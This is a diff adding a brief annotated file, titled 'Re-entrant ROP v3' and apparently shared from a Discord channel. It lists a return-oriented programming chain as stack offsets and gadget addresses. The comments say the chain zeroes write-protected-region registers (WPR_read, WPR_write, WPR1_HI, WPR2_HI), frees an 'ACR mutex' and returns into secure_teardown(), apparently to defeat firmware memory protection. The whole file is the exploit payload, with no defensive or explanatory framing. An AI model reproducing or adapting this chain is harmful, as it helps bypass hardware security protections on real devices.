@@ -1,0 +1,21 @@
+// Re-entrant ROP v3
+// July 25, 2026
+// https://discord.com/channels/1520424135245693040/1528203247586902150/1530573583523254385
+ 
+ 1900     00000007    <- Value restored by f100_field_save_restore(), sets resetPLM to 0xff
+
+ FF5C     000010b9    <- Write 1: Usefull stuff 
+﻿
+ FF74     000010b9    <- Write 2: Usefull stuff 
+﻿
+ FF8C     000010b9    <- Write 3: WPR_read (0x1FA814) = 0
+﻿
+ FFA4     000010b9    <- Write 4: WPR_write (0x1FA818) = 0
+﻿
+ FFBC     000010b9    <- Write 5:  WPR1_HI (0x1FA81C) = 0
+﻿
+ FFD4     000010b9    <- Write 6: WPR2_HI (0x1FA828) = 0
+﻿
+ FFEC     00001b44    <- Free ACR mutex - set_1180f8_bit24()
+﻿
+ FFFC     00007f2f    <- Return to 0x7f2f in secure_teardown()
